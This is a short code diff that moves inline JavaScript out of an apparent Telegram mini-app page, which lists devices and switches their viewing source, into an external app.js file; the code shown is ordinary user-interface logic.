-            method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ command: mode })
-        });
-        await new Promise(r => setTimeout(r, 1400));
-        stopViewing(true);
-        await startViewing(devId, name, true, mode);
-    } catch (e) {
-        currentSource = previousSource;
-        setActiveSourceButton(previousSource);
-        toast('Gagal beralih source', 'error');
-    } finally {
-        document.querySelectorAll('.source-btn').forEach(b => b.disabled = false);
-        switching = false;
-    }
-}
-
-document.querySelectorAll('.source-btn').forEach(btn => {
-    btn.onclick = () => switchSource(btn.dataset.source);
-});
-
-document.getElementById('btn-back').onclick = () => stopViewing();
-document.getElementById('btn-stop').onclick = () => stopViewing();
-document.getElementById('btn-refresh').onclick = () => { loadDevices(); try { tg.HapticFeedback.impactOccurred('light'); } catch (e) {} };
-document.getElementById('btn-refresh-2').onclick = () => { loadDevices(); try { tg.HapticFeedback.impactOccurred('light'); } catch (e) {} };
-document.getElementById('btn-pair-new').onclick = () => tg.close();
-
-loadDevices();
-setInterval(() => {
-    const viewerHidden = document.getElementById('viewer-view').classList.contains('hidden');
-    const sheetHidden = document.getElementById('detail-sheet').classList.contains('hidden');
-    const termHidden = document.getElementById('terminal-modal').classList.contains('hidden');
-    if (viewerHidden && sheetHidden && termHidden) loadDevices(false);
-}, 15000);
+    <!-- Script -->
+    <script src="/miniapp/app.js"></script>
+</body>
+</html>
